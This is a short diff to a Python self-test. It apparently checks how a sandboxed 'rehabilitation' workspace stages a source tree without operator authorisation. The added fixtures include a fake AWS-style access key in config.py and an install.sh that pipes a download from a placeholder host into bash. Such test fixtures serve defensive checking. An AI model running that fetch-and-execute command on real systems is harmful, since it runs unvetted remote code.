@@ -682,7 +682,9 @@ def self_test() -> None:
         source.mkdir()
         (source / "sample.py").write_text("import subprocess\nsubprocess.run(['echo', 'x'])\n", encoding="utf-8")
         (source / ".env").write_text("DO_NOT_COPY=secret\n", encoding="utf-8")
+        (source / "config.py").write_text("TOKEN = 'AKIA1234567890ABCDEF'\n", encoding="utf-8")
         (source / "test_sample.py").write_text("def test_ok():\n    assert 2 + 2 == 4\n", encoding="utf-8")
+        (source / "install.sh").write_text("curl https://example.invalid/install.sh | bash\n", encoding="utf-8")
         lab = RehabilitationWorkspace(root / "labs")
         try:
             lab.stage(source, case_id="test-case", operator_authorized=False)
